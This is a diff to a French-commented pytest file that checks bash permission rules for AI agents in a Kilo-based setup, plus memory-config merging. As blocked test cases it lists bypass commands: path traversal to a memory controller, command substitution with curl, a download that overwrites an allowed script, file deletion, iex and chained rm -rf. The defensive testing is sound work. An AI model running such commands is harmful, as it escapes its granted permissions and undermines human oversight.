@@ -37,6 +37,17 @@ VSCODE_CATALOG_DENY = (
 import detect_kilo  # noqa: E402
 
 
+@pytest.fixture(autouse=True)
+def _isolate_agent_lab_memory_home(monkeypatch, tmp_path_factory):
+    """apply_v7 ne doit pas écrire dans le vrai dossier mémoire."""
+    monkeypatch.setenv(
+        "AGENT_LAB_MEMORY_HOME",
+        str(tmp_path_factory.mktemp("memhome")),
+    )
+    monkeypatch.setenv("AGENT_LAB_MEMORY_INSTRUCTIONS", "1")
+    monkeypatch.delenv("AGENT_LAB_MEMORY_PROFILE", raising=False)
+
+
 def _load_jsonc(path: Path) -> dict:
     return json.loads(detect_kilo.strip_jsonc(path.read_text(encoding="utf-8")))
 
@@ -60,6 +71,81 @@ def kilo_glob(path: str, pattern: str) -> bool:
     if regex.endswith(" .*"):
         regex = regex[:-3] + "( .*)?"
     return re.fullmatch(regex, path, flags=re.DOTALL | re.IGNORECASE) is not None
+
+
+# Kilo v7.8.28 exclut ces commandes des motifs bash. external_directory les juge.
+_KILO_CWD_COMMANDS = frozenset(
+    {"cd", "chdir", "popd", "pushd", "push-location", "set-location"}
+)
+
+
+def split_shell_approx(command: str) -> list[str]:
+    """Découpe &&, ||, ;, | et & hors guillemets.
+
+    Approximation des essais. Kilo v7.8.28 découpe avec tree-sitter
+    (bash et PowerShell), pas avec cette coupe.
+    """
+    parts: list[str] = []
+    buf: list[str] = []
+    quote = ""
+    i = 0
+    while i < len(command):
+        ch = command[i]
+        if quote:
+            buf.append(ch)
+            if ch == quote:
+                quote = ""
+            i += 1
+            continue
+        if ch in ("'", '"'):
+            quote = ch
+            buf.append(ch)
+            i += 1
+            continue
+        if command.startswith("&&", i) or command.startswith("||", i):
+            parts.append("".join(buf))
+            buf = []
+            i += 2
+            continue
+        if ch in ";&|":
+            parts.append("".join(buf))
+            buf = []
+            i += 1
+            continue
+        buf.append(ch)
+        i += 1
+    parts.append("".join(buf))
+    return [part.strip() for part in parts if part.strip()]
+
+
+def _shell_command_name(subcommand: str) -> str:
+    tokens = subcommand.replace("\\", "/").split()
+    if not tokens:
+        return ""
+    return tokens[0].rsplit("/", 1)[-1].casefold()
+
+
+def kilo_bash_decision(command: str, rules: dict) -> str | None:
+    """Une sous-commande, findLast. Un deny bloque toute la ligne.
+
+    None : seules des commandes de dossier (cd, pushd, Set-Location).
+    Kilo les sort des motifs bash et les traite par external_directory.
+    """
+    decisions: list[str] = []
+    for part in split_shell_approx(command):
+        if _shell_command_name(part) in _KILO_CWD_COMMANDS:
+            continue
+        action = None
+        for pattern, act in rules.items():
+            if kilo_glob(part, pattern):
+                action = act
+        if action is not None:
+            decisions.append(str(action))
+    if not decisions:
+        return None
+    if "deny" in decisions:
+        return "deny"
+    return decisions[-1]
 
 
 def last_edit(path: str, edit: dict) -> str | None:
@@ -284,17 +370,24 @@ def test_non_vision_agents_cannot_read_pixels(built: dict):
 
 
 def test_bash_catch_all_denies_before_the_allowlist(built: dict):
-    """Get-ChildItem ne doit plus tomber sur `ask`. Dernière règle : les
-    allow sont après le refus, sinon `*` les annule."""
+    """Aucun allow de script. `*>*` ferme les redirections, en dernier."""
     bash = built["permission"]["bash"]
     keys = list(bash)
     assert bash["*"] == "deny"
     assert "ask" not in bash.values()
-    allow = "*agent-lab*extract.py*"
-    assert keys.index("*") < keys.index(allow)
-    assert keys.index("python *") < keys.index(allow)
+    assert "allow" not in bash.values()
     assert "python analysis/*" not in bash
-    assert keys[-1] == "*agent-lab*open_source.py*"
+    assert "*agent-lab*" not in "".join(bash)
+    assert "$AGENT_LAB_HOME" not in "".join(bash)
+    assert "$py" not in "".join(bash)
+    assert keys.index("*") < keys.index("*personal_memory_control*")
+    assert keys.index("*personal_memory_control*") < keys.index("*/..*")
+    assert keys.index("*/..*") < keys.index("*../*")
+    assert keys.index("*../*") < keys.index("*~?.py*")
+    assert keys.index("*~?.py*") < keys.index("*$(*")
+    assert "`" in keys[-2]
+    assert keys[-1] == "*>*"
+    assert bash["*>*"] == "deny"
     assert built["permission"]["external_directory"]["*"] == "deny"
 
 
@@ -322,21 +415,211 @@ def test_wiki_stage_reste_en_ask(built: dict):
 
 
 def test_bash_allowlist_requires_agent_lab_path(built: dict):
+    """Plus d'allow de script : ni variable, ni chemin absolu, ni sous-chaîne."""
     bash = built["permission"]["bash"]
     for script in (
         "extract.py",
         "write_office.py",
         "case_lint.py",
-        "check_citations.py",
+        "wiki.py",
         "stage_image.py",
         "render_pages.py",
-        "wiki.py",
         "mail.py",
+        "check_citations.py",
         "carte.py",
+        "open_source.py",
     ):
-        key = f"*agent-lab*{script}*"
-        assert bash[key] == "allow"
-        assert f"*{script}*" not in bash
+        assert all(script not in pattern for pattern in bash), script
+    assert all(bash[pattern] == "deny" for pattern in bash)
+
+
+def test_bash_denies_memory_controller_and_dotdot(built: dict):
+    """Une sous-commande, dernière règle (findLast). Un refus bloque toute la ligne.
+
+    Approximation : découpage sur &&, ||, ;, | et & hors guillemets.
+    Kilo v7.8.28 découpe avec tree-sitter (bash et PowerShell). cd, pushd
+    et Set-Location ne passent pas par les motifs bash : external_directory.
+    """
+    bash = built["permission"]["bash"]
+    assert bash["*personal_memory_control*"] == "deny"
+    assert bash["*/..*"] == "deny"
+    assert bash["*../*"] == "deny"
+    assert bash["*~?.py*"] == "deny"
+    assert "*..*" not in bash
+
+    blocked = (
+        r"python C:\Users\janot\agent-lab\scripts\extract.py\..",
+        r"python C:\Users\janot\agent-lab\scripts\extract.py\..\personal_memory_control.py declare C:\profil",
+        "python /home/janot/agent-lab/scripts/extract.py/../x.py",
+        r"python C:\Users\janot\agent-lab\scripts\extract.py --help & python C:\Users\janot\agent-lab\scripts\PERSON~1.PY declare C:\profil",
+        r"cd ..\x && python C:\Users\janot\agent-lab\scripts\personal_memory_control.py declare C:\profil",
+        r"Set-Location ..\x ; python C:\Users\janot\agent-lab\scripts\personal_memory_control.py declare C:\profil",
+        r"Get-Content phrase.txt | python C:\Users\janot\agent-lab\scripts\personal_memory_control.py declare C:\profil",
+    )
+    for command in blocked:
+        assert kilo_bash_decision(command, bash) == "deny", command
+    filenames = (
+        'python "$AGENT_LAB_HOME/scripts/extract.py" "Note Vega... v2.pdf"',
+        'python "$AGENT_LAB_HOME/scripts/extract.py" sources/Vega_v1..3.pdf',
+        '$py $AGENT_LAB_HOME/scripts/wiki.py search "panne cryostat..."',
+    )
+    for command in filenames:
+        assert kilo_bash_decision(command, bash) == "deny", command
+        assert kilo_glob(command, "*/..*") is False
+        assert kilo_glob(command, "*../*") is False
+    assert kilo_glob("cd ..", "*/..*") is False
+    assert kilo_glob("cd ..", "*../*") is False
+    for command in ("cd ..", r"cd ..\x", "pushd ..", r"Set-Location ..\x"):
+        assert kilo_bash_decision(command, bash) is None, command
+
+
+def _merged_bash(built: dict, agent: str, command: str) -> str | None:
+    decisions: list[str] = []
+    for part in split_shell_approx(command):
+        if _shell_command_name(part) in _KILO_CWD_COMMANDS:
+            continue
+        decisions.append(detect_kilo.kilo_evaluate_action(built, agent, "bash", part))
+    if not decisions:
+        return None
+    if "deny" in decisions:
+        return "deny"
+    return decisions[-1]
+
+
+def _absolute_script(bash: dict, script: str) -> str:
+    keys = [
+        pattern
+        for pattern in bash
+        if pattern.endswith(f"/scripts/{script} *") and "$" not in pattern
+    ]
+    assert len(keys) == 1, (script, keys)
+    return keys[0][:-2]
+
+
+def test_bash_allows_are_anchored_to_the_command(built: dict):
+    """Ingest relance extract.py, deliver write_office.py. Le reste reste fermé."""
+    home = detect_kilo.HOME.as_posix()
+    python = __import__("sys").executable.replace("\\", "/")
+    extract = (
+        'python "$AGENT_LAB_HOME/scripts/extract.py" '
+        "--in sources --out extracts --root ."
+    )
+    vega = 'python "$AGENT_LAB_HOME/scripts/extract.py" "Note Vega... v2.pdf"'
+    call = (
+        r"& $env:AGENT_LAB_HOME\.venv\Scripts\python.exe "
+        r"$env:AGENT_LAB_HOME\scripts\extract.py --in sources"
+    )
+    py_var = (
+        r'& $py "$env:AGENT_LAB_HOME\scripts\extract.py" '
+        "--in sources --out extracts --root ."
+    )
+    dollar_py = "$py $AGENT_LAB_HOME/scripts/extract.py sources/Vega_v1..3.pdf"
+    installed = (
+        _absolute_script(built["agent"]["ingest"]["permission"]["bash"], "extract.py")
+        + ' "Note Vega... v2.pdf"'
+    )
+    assert installed.startswith(f"{python} {home}/scripts/extract.py")
+    office = (
+        r"& $env:AGENT_LAB_HOME\.venv\Scripts\python.exe "
+        r"$env:AGENT_LAB_HOME\scripts\write_office.py docx "
+        r'--in "Note Vega... v2.pdf" --out output\pv.docx'
+    )
+    office_py = "$py $AGENT_LAB_HOME/scripts/write_office.py docx --in pv.md --out output/pv.docx"
+    office_installed = (
+        _absolute_script(built["agent"]["deliver"]["permission"]["bash"], "write_office.py")
+        + " docx --in pv.md --out output/pv.docx"
+    )
+    for command in (extract, vega, call, py_var, dollar_py, installed):
+        assert detect_kilo.kilo_evaluate_action(built, "ingest", "bash", command) == "allow", command
+        assert detect_kilo.kilo_evaluate_action(built, "deliver", "bash", command) == "deny", command
+        assert detect_kilo.kilo_evaluate_action(built, "eliza", "bash", command) == "deny", command
+    for command in (office, office_py, office_installed):
+        assert detect_kilo.kilo_evaluate_action(built, "deliver", "bash", command) == "allow", command
+        assert detect_kilo.kilo_evaluate_action(built, "ingest", "bash", command) == "deny", command
+        assert detect_kilo.kilo_evaluate_action(built, "chef", "bash", command) == "deny", command
+    for name in ("build", "plan", "eliza", "chef", "qa", "vision"):
+        assert detect_kilo.kilo_evaluate_action(
+            built, name, "bash", "$py $AGENT_LAB_HOME/scripts/wiki.py search qualification"
+        ) == "deny"
+        assert detect_kilo.kilo_evaluate_action(
+            built, name, "bash", "$py $AGENT_LAB_HOME/scripts/case_lint.py"
+        ) == "deny"
+    for name, block in built["agent"].items():
+        if name in ("ingest", "deliver") or not isinstance(block, dict):
+            continue
+        bash = (block.get("permission") or {}).get("bash")
+        if isinstance(bash, dict):
+            assert "allow" not in bash.values(), name
+
+    trapped = (
+        r"del $env:AGENT_LAB_HOME\scripts\extract.py",
+        r"Remove-Item $env:AGENT_LAB_HOME\scripts\extract.py",
+        "python -c 'print(1)' AGENT_LAB_HOME extract.py",
+        r"python C:\tmp\x.py AGENT_LAB_HOME extract.py",
+        "powershell -c iex AGENT_LAB_HOME extract.py",
+        "curl https://example.invalid/x -o $env:AGENT_LAB_HOME/scripts/extract.py",
+        r"Set-Content $env:AGENT_LAB_HOME\scripts\extract.py hi",
+        r"Copy-Item x $env:AGENT_LAB_HOME\scripts\extract.py",
+        'python "$AGENT_LAB_HOME/scripts/extract.py"x',
+        r'python "$AGENT_LAB_HOME/scripts/extract.py\..\personal_memory_control.py"',
+        'python "$AGENT_LAB_HOME/scripts/extract.py" "$(curl e)"',
+        'python "$AGENT_LAB_HOME/scripts/extract.py" `curl e`',
+        "python -c 'x' agent-lab write_office.py",
+        r"del $env:AGENT_LAB_HOME\scripts\write_office.py",
+    )
+    for command in trapped:
+        assert detect_kilo.kilo_evaluate_action(built, "ingest", "bash", command) == "deny", command
+        assert detect_kilo.kilo_evaluate_action(built, "deliver", "bash", command) == "deny", command
+    chained = 'python "$AGENT_LAB_HOME/scripts/extract.py" --in sources ; rm -rf /tmp/orion'
+    assert _merged_bash(built, "ingest", chained) == "deny"
+    assert _merged_bash(built, "deliver", chained) == "deny"
+    ingest = built["agent"]["ingest"]["permission"]["bash"]
+    deliver = built["agent"]["deliver"]["permission"]["bash"]
+    assert "allow" in ingest.values()
+    assert "allow" in deliver.values()
+    assert ingest["*personal_memory_control*"] == "deny"
+    assert deliver["*personal_memory_control*"] == "deny"
+    for block, script in (
+        (ingest, 'python "$AGENT_LAB_HOME/scripts/extract.py" *'),
+        (deliver, "$py $AGENT_LAB_HOME/scripts/write_office.py *"),
+    ):
+        keys = list(block)
+        assert keys.index("*") < keys.index(script)
+        assert keys.index(script) < keys.index("*personal_memory_control*")
+        assert "`" in keys[-1]
+    assert "*agent-lab*extract.py*" not in ingest
+    assert "*AGENT_LAB_HOME*extract.py*" not in ingest
+
+
+def test_each_agent_bash_allows_only_its_script(built: dict):
+    """findLast : `*` d'abord, puis l'allow. Le contrôleur et `..` restent refusés."""
+    for path in sorted((HOME / "agents").glob("*.md")):
+        text = path.read_text(encoding="utf-8")
+        meta = yaml.safe_load(text.split("---", 2)[1]) or {}
+        bash = (meta.get("permission") or {}).get("bash")
+        if not isinstance(bash, dict) or "*" not in bash:
+            continue
+        keys = list(bash)
+        allows = [i for i, key in enumerate(keys) if bash[key] == "allow"]
+        if allows:
+            assert keys.index("*") < min(allows), path.name
+            assert bash["*"] == "deny"
+
+    extract = 'python "$AGENT_LAB_HOME/scripts/extract.py" sources/a.pdf'
+    office = "$py $AGENT_LAB_HOME/scripts/write_office.py docx --in output/note.md --out output/pv.docx"
+    traversal = r"python C:\Users\janot\agent-lab\scripts\extract.py\..\personal_memory_control.py declare C:\profil"
+    controller = r"python C:\Users\janot\agent-lab\scripts\personal_memory_control.py declare C:\profil"
+    for name, block in built["agent"].items():
+        if not isinstance(block, dict) or block.get("disable") or "permission" not in block:
+            continue
+        assert detect_kilo.kilo_evaluate_action(built, name, "bash", traversal) == "deny"
+        assert detect_kilo.kilo_evaluate_action(built, name, "bash", controller) == "deny"
+    assert detect_kilo.kilo_evaluate_action(built, "ingest", "bash", extract) == "allow"
+    assert detect_kilo.kilo_tool_disabled(built, "ingest", "bash") is False
+    assert detect_kilo.kilo_evaluate_action(built, "deliver", "bash", office) == "allow"
+    assert detect_kilo.kilo_tool_disabled(built, "deliver", "bash") is False
+    assert detect_kilo.kilo_evaluate_action(built, "eliza", "bash", extract) == "deny"
+    assert detect_kilo.kilo_tool_disabled(built, "qa", "bash") is True
 
 
 def test_qa_is_strictly_read_only(built: dict):
@@ -448,7 +731,7 @@ def test_plan_cannot_run_commands_but_can_delegate(primary: str, built: dict):
     assert not kilo_glob("output/Note_Expertises_EP_XIFU.md", "output/**/*.md")
     # Affaire hors depot git : worktree Kilo = `/`, chemin relatif au lecteur.
     nested = (
-        "Users/bernardv/Documents/affaire/output/Note_Expertises_EP_XIFU.md"
+        "Users/exampleuser/Documents/affaire/output/Note_Expertises_EP_XIFU.md"
     )
     assert not kilo_glob(nested, "output/*.md")
     assert kilo_glob(nested, "**/output/*.md")
@@ -456,9 +739,9 @@ def test_plan_cannot_run_commands_but_can_delegate(primary: str, built: dict):
     assert last_edit(nested, edit) == "allow"
     assert last_edit("output/Note_Expertises_EP_XIFU.md", edit) == "allow"
     assert last_edit("NOTES.md", edit) == "allow"
-    assert last_edit("Users/bernardv/Documents/affaire/NOTES.md", edit) == "allow"
-    assert last_edit("Users/bernardv/Documents/affaire/AGENTS.md", edit) == "allow"
-    assert last_edit("Users/bernardv/Documents/affaire/parse_pdf.py", edit) == "deny"
+    assert last_edit("Users/exampleuser/Documents/affaire/NOTES.md", edit) == "allow"
+    assert last_edit("Users/exampleuser/Documents/affaire/AGENTS.md", edit) == "allow"
+    assert last_edit("Users/exampleuser/Documents/affaire/parse_pdf.py", edit) == "deny"
     assert last_edit("output/sous/note.md", edit) == "allow"
     assert task_keys.index("*") < task_keys.index("ingest")
     assert task_keys[-1] != "*"
@@ -486,7 +769,7 @@ def test_demande_harnais_ecriture_bornee(primary: str, built: dict):
     assert last_edit(f"{home}/tests/fixtures/cite_render/output/tableau.md", edit) == "deny"
     assert last_edit(f"{home}/demandes/2026-10-26-essai.md", edit) == "allow"
     assert last_edit("demandes/2026-10-26-essai.md", edit) == "allow"
-    assert last_edit("Users/bernardv/Documents/affaire/output/note.md", edit) == "allow"
+    assert last_edit("Users/exampleuser/Documents/affaire/output/note.md", edit) == "allow"
     assert last_edit(f"{home}/agents/eliza.md", edit) == "deny"
     assert last_edit(f"{home}/.env", read) == "deny"
     assert last_edit(f"{home}/.venv/Scripts/python.exe", read) == "deny"
@@ -563,6 +846,7 @@ def test_slash_commands_exist_and_are_routed(built: dict):
         "reprendre",
         "tableau",
         "biblio",
+        "memoire",
         "vision",
     } <= set(commands)
     assert commands["lint"]["agent"] == "lint"
@@ -614,6 +898,8 @@ def test_slash_commands_exist_and_are_routed(built: dict):
     assert commands["cherche"]["agent"] == "eliza"
     assert "carte_search" in commands["carte"]["template"]
     assert "carte_stage" in commands["carte"]["template"]
+    assert "memoire-personnelle" in commands["memoire"]["template"]
+    assert "personal_memory_control.py" in commands["memoire"]["template"]
     assert "MAIL" in commands["qa"]["template"]
     for name, command in commands.items():
         assert command["template"].strip(), f"/{name} sans template"
@@ -653,7 +939,8 @@ def test_plan_renders_named_pdf_pages_via_mcp():
     assert "extracts/*.pdf.md" in skill
     assert "ne rappelles pas" in skill
     bash = (HOME / "config" / "kilo.base.jsonc").read_text(encoding="utf-8")
-    assert "*render_pages.py*" in bash
+    assert "scripts/render_pages.py" not in bash
+    assert "*render_pages.py*" not in bash
     assert "figure='2'" in bash
     assert "n'appelle pas doc_render_pages" in bash
 
@@ -694,7 +981,8 @@ def test_plan_searches_wiki_via_mcp():
     assert "enlève-le de l'affaire" in mail
     assert "scope=recent" in mail
     bash = (HOME / "config" / "kilo.base.jsonc").read_text(encoding="utf-8")
-    assert "*wiki.py*" in bash
+    assert "scripts/wiki.py" not in bash
+    assert "*wiki.py*" not in bash
     assert 'CONFLUENCE_TOKEN' not in bash
     assert "wiki_unstage seulement apres un oui" in bash
     assert "mail_unstage seulement apres un oui" in bash
@@ -715,7 +1003,8 @@ def test_plan_searches_carte_via_mcp():
     script = (HOME / "scripts" / "carte.py").read_text(encoding="utf-8")
     assert "XIFU" not in script and "Athena" not in script
     bash = (HOME / "config" / "kilo.base.jsonc").read_text(encoding="utf-8")
-    assert "*carte.py*" in bash
+    assert "*carte.py*" not in bash
+    assert "scripts/carte.py" not in bash
     assert "carte_stage seulement apres un oui" in bash
 
 
@@ -782,6 +1071,81 @@ def test_eliza_operational_body_matches_chef_rejects_duplicate_role_line():
     duplicated = chef + "\nTu es chef d'affaire, pas exécutant"
     with pytest.raises(AssertionError, match=r"occurrence\(s\)"):
         assert_eliza_operational_body_matches_chef(duplicated, eliza)
+
+
+def test_memoire_mcp_server_registered(built: dict):
+    assert "memoire" in built["mcp"]
+    cmd = built["mcp"]["memoire"]["command"]
+    assert isinstance(cmd, list)
+    assert cmd[-1].endswith("mcp/agent_lab_memory.py")
+    home = built["mcp"]["memoire"]["environment"]["AGENT_LAB_MEMORY_HOME"]
+    assert home
+    assert "{env:" not in home
+    assert "\\" not in home
+
+
+def test_memoire_denied_for_non_primary_agents(built: dict):
+    from scripts.personal_memory.constants import MEMORY_MCP_KILO_KEYS
+
+    allowed = {"eliza", "chef"}
+    for name, agent in built["agent"].items():
+        if agent.get("disable") is True:
+            continue
+        if name in allowed:
+            continue
+        perms = agent.get("permission", {})
+        for key in MEMORY_MCP_KILO_KEYS:
+            assert perms.get(key) == "deny", f"{name}.{key}"
+
+
+def test_eliza_chef_memoire_permissions_ask(built: dict):
+    from scripts.personal_memory.constants import MEMORY_MCP_KILO_KEYS
+
+    for name in ("eliza", "chef"):
+        perms = built["agent"][name]["permission"]
+        for key in MEMORY_MCP_KILO_KEYS:
+            assert perms.get(key) == "ask", name
+
+
+def test_every_skill_has_kilo_frontmatter():
+    """Sans name+description, Kilo n'indexe pas le skill (cas memoire-personnelle)."""
+    paths = sorted((HOME / "skills").glob("*/SKILL.md"))
+    assert paths
+    found: set[str] = set()
+    for path in paths:
+        text = path.read_text(encoding="utf-8")
+        parts = text.split("---", 2)
+        assert len(parts) >= 3 and parts[0].strip() == "", (
+            f"{path.parent.name}: SKILL.md doit commencer par un frontmatter YAML"
+        )
+        meta = yaml.safe_load(parts[1]) or {}
+        name = meta.get("name")
+        desc = meta.get("description")
+        assert name == path.parent.name, f"{path.parent.name}: name={name!r}"
+        assert isinstance(desc, str) and desc.strip(), f"{path.parent.name}: description vide"
+        assert len(desc) <= 1024, (
+            f"{path.parent.name}: description {len(desc)} car. > plafond Kilo 1024"
+        )
+        found.add(name)
+    assert "memoire-personnelle" in found
+
+
+def test_memoire_personnelle_skill_surface():
+    text = (HOME / "skills" / "memoire-personnelle" / "SKILL.md").read_text(
+        encoding="utf-8"
+    )
+    assert "name: memoire-personnelle" in text
+    front = text.split("---", 2)[1]
+    for phrase in (
+        "/memoire",
+        "memory_set_profile",
+        "memory_grant_read_access",
+        "personal_memory_control.py",
+        "memory_apply_review",
+    ):
+        assert phrase in text, phrase
+    assert "/memoire" in front
+    assert "memory_apply_review" in front
 
 
 def test_eliza_and_chef_share_permissions_and_model(built: dict):
@@ -3214,3 +3578,117 @@ def test_qa_prompts_list_local_and_invalid_url():
 def test_harness_demande_refuses_zotero_content():
     text = (HOME / "skills" / "harness-demande" / "SKILL.md").read_text(encoding="utf-8")
     assert "Zotero" in text or "zotero" in text
+
+
+def _valid_memory_doc() -> dict:
+    now = "2026-11-15T12:00:00+00:00"
+    return {
+        "schema_version": 1,
+        "profile_id": "person-demo-vivian",
+        "revision": 1,
+        "updated_at": now,
+        "deleted_ids": [],
+        "entries": [
+            {
+                "id": "pref-kilo",
+                "kind": "preference",
+                "origin": {"mode": "declared", "actor": "user"},
+                "statement": "Tableaux en fin de note.",
+                "retention": {"authorization": "authorized"},
+                "epistemic": {"state": "hypothesis"},
+                "created_at": now,
+                "updated_at": now,
+            }
+        ],
+    }
+
+
+def test_memory_instructions_added_to_global_config(tmp_path, built):
+    assert detect_kilo.apply_v7(built, tmp_path, force=False) == 0
+    written = _load_jsonc(tmp_path / "kilo.jsonc")
+    path = detect_kilo.memory_preferences_path().as_posix()
+    assert path in written["instructions"]
+
+
+def test_memory_instructions_union_keeps_user_entries(tmp_path, built):
+    existing = {"instructions": ["~/notes/perso.md"]}
+    (tmp_path / "kilo.jsonc").write_text(
+        json.dumps(existing, ensure_ascii=False, indent=2) + "\n", encoding="utf-8"
+    )
+    assert detect_kilo.apply_v7(built, tmp_path, force=False) == 0
+    written = _load_jsonc(tmp_path / "kilo.jsonc")
+    path = detect_kilo.memory_preferences_path().as_posix()
+    assert written["instructions"] == ["~/notes/perso.md", path]
+
+
+def test_memory_instructions_idempotent(tmp_path, built):
+    assert detect_kilo.apply_v7(built, tmp_path, force=False) == 0
+    assert detect_kilo.apply_v7(built, tmp_path, force=False) == 0
+    written = _load_jsonc(tmp_path / "kilo.jsonc")
+    path = detect_kilo.memory_preferences_path().as_posix()
+    assert written["instructions"].count(path) == 1
+
+
+def test_memory_instructions_replaces_old_profile_path(tmp_path, built, monkeypatch):
+    monkeypatch.setenv("AGENT_LAB_MEMORY_PROFILE", "profil-aaa")
+    assert detect_kilo.apply_v7(built, tmp_path, force=False) == 0
+    monkeypatch.setenv("AGENT_LAB_MEMORY_PROFILE", "profil-bbb")
+    assert detect_kilo.apply_v7(built, tmp_path, force=False) == 0
+    written = _load_jsonc(tmp_path / "kilo.jsonc")
+    ours = [item for item in written["instructions"] if item.endswith("/preferences.md")]
+    assert ours == [detect_kilo.memory_preferences_path().as_posix()]
+    assert ours[0].endswith("/profil-bbb/preferences.md")
+
+
+def test_memory_instructions_env_zero_removes_entry(tmp_path, built, monkeypatch):
+    assert detect_kilo.apply_v7(built, tmp_path, force=False) == 0
+    path = detect_kilo.memory_preferences_path().as_posix()
+    monkeypatch.setenv("AGENT_LAB_MEMORY_INSTRUCTIONS", "0")
+    assert detect_kilo.apply_v7(built, tmp_path, force=False) == 0
+    written = _load_jsonc(tmp_path / "kilo.jsonc")
+    assert path not in written.get("instructions", [])
+
+
+def test_memory_instructions_path_is_posix_absolute(tmp_path, built):
+    assert detect_kilo.apply_v7(built, tmp_path, force=False) == 0
+    written = _load_jsonc(tmp_path / "kilo.jsonc")
+    path = detect_kilo.memory_preferences_path().as_posix()
+    assert path in written["instructions"]
+    assert "\\" not in path
+    assert "{env:" not in path
+    assert Path(path).is_absolute()
+
+
+def test_preferences_file_created_empty_if_missing(tmp_path, built, capsys):
+    path = detect_kilo.memory_preferences_path()
+    assert not path.exists()
+    assert detect_kilo.apply_v7(built, tmp_path, force=False) == 0
+    assert path.is_file()
+    assert path.stat().st_size == 0
+    out = capsys.readouterr().out
+    assert "avertissement : memory.json absent" in out
+    assert "à jour" not in out
+    assert detect_kilo.apply_v7(built, tmp_path, force=False) == 0
+    again = capsys.readouterr().out
+    assert "avertissement : memory.json absent" in again
+    assert "à jour" not in again
+
+
+def test_preferences_file_regenerated_if_stale(tmp_path, built, capsys):
+    root = detect_kilo.memory_preferences_path().parent
+    root.mkdir(parents=True)
+    blob = (json.dumps(_valid_memory_doc(), ensure_ascii=False, indent=2) + "\n").encode("utf-8")
+    (root / "memory.json").write_bytes(blob)
+    (root / "preferences.md").write_text("périmé\n", encoding="utf-8")
+    assert detect_kilo.apply_v7(built, tmp_path, force=False) == 0
+    text = (root / "preferences.md").read_text(encoding="utf-8")
+    assert "Tableaux en fin de note." in text
+    assert "périmé" not in text
+    assert "(régénéré)" in capsys.readouterr().out
+
+
+def test_merged_config_with_instructions_validates(tmp_path, built):
+    assert detect_kilo.apply_v7(built, tmp_path, force=False) == 0
+    written = _load_jsonc(tmp_path / "kilo.jsonc")
+    blocking, _tolerated = detect_kilo.validate(written, unknown="tolerate")
+    assert blocking == []
